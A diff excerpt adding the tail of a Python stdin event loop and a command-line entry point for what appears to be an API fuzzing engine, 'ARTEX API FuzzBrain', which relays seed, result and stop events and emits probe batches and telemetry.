+    for raw_line in sys.stdin:
+        line = raw_line.strip()
+        if not line:
+            continue
+        try:
+            msg = json.loads(line)
+        except Exception:
+            continue
+        ev = msg.get("event", "")
+        if ev == "STOP":
+            emit({"event": "BRAIN_DONE", **engine.telemetry(is_running=False)})
+            return 0
+        if ev == "INJECT_SEED":
+            seed = msg.get("seed")
+            if isinstance(seed, dict):
+                engine.handle_inject_seed(seed)
+        elif ev == "RESULT":
+            engine.handle_result(msg)
+
+        stag = engine.check_stagnation()
+        if stag:
+            emit(stag)
+
+        nxt = engine.next_batch(batch_size=8)
+        if nxt:
+            emit({"event": "PROBES", "batch": nxt})
+        emit(engine.telemetry(is_running=True))
+
+        if not nxt and not engine.pending and not engine.queue:
+            emit({"event": "BRAIN_DONE", **engine.telemetry(is_running=False)})
+            return 0
+
+    emit({"event": "BRAIN_DONE", **engine.telemetry(is_running=False)})
+    return 0
+
+
+def main():
+    ap = argparse.ArgumentParser(description="ARTEX API FuzzBrain Stateful Reasoning Stream")
+    sub = ap.add_subparsers(dest="cmd", required=True)
+    p_one = sub.add_parser("oneshot")
+    p_one.add_argument("--harness", required=True)
+    p_one.add_argument("--session-id", default="")
+    p_one.add_argument("--max-requests", type=int, default=1000)
+    p_one.add_argument("--plateau-sec", type=int, default=60)
+    args = ap.parse_args()
+    if args.cmd == "oneshot":
+        sys.exit(run_oneshot(args.harness, args.max_requests, args.plateau_sec))
+
+
+if __name__ == "__main__":
+    main()
